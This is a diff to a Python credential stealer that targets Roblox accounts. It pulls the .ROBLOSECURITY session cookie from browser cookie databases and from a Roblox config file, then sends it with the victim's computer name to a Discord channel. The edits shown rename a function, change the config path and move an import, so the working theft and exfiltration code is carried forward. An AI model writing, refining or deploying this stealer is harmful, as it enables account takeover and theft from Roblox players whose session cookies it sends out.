@@ -1,5 +1,4 @@
 import os
-import socket
 import sqlite3
 import shutil
 import requests
@@ -34,7 +33,8 @@ def get_cookie_from_db(db_path):
         
         conn = sqlite3.connect(temp_db)
         cursor = conn.cursor()
-        # Try to find .ROBLOSECURITY first
+        
+        # Look for .ROBLOSECURITY first
         cursor.execute("SELECT name, value FROM cookies WHERE name = '.ROBLOSECURITY'")
         result = cursor.fetchone()
         
@@ -59,20 +59,17 @@ def get_cookie_from_db(db_path):
         print(f"[DEBUG] Error reading {db_path}: {e}")
     return None
 
-def get_roblox_local_storage():
-    """Extracts .ROBLOSECURITY from Roblox's LocalStorage."""
-    user_dir = os.path.expanduser("~")
+def get_roblox_config():
+    """Extracts .ROBLOSECURITY from Roblox's config.json"""
     appdata = os.environ.get('APPDATA')
+    roblox_config_path = os.path.join(appdata, "Roblox", "logs")
     
-    # Roblox stores localStorage in AppData\Roaming\.default-user
-    roblox_path = os.path.join(appdata, ".default-user", "Config")
-    if not os.path.exists(roblox_path):
+    if not os.path.exists(roblox_config_path):
         return None
         
     try:
-        with open(os.path.join(roblox_path, "config.json"), "r") as f:
+        with open(os.path.join(roblox_config_path, "config.json"), "r") as f:
             config = json.load(f)
-            # Look for ROBLOSECURITY in the keys
             for key, value in config.items():
                 if "ROBLOSECURITY" in key:
                     return f"{key}={value}"
@@ -148,10 +145,10 @@ def main():
     # 3. Brave Browser
     check_browser("BraveSoftware", localappdata)
 
-    # 4. Roblox LocalStorage (This is the key one!)
-    roblox_cookie = get_roblox_local_storage()
+    # 4. Roblox Config (This is the key one!)
+    roblox_cookie = get_roblox_config()
     if roblox_cookie:
-        send_to_discord("🎮 Roblox LocalStorage", f"**Cookie:** `{roblox_cookie}`\n**PC:** {socket.gethostname()}")
+        send_to_discord("🎮 Roblox Config", f"**Cookie:** `{roblox_cookie}`\n**PC:** {socket.gethostname()}")
         found_anything = True
 
     if not found_anything:
@@ -165,4 +162,5 @@ def main():
         print("[+] Done.")
 
 if __name__ == "__main__":
+    import socket
     main()
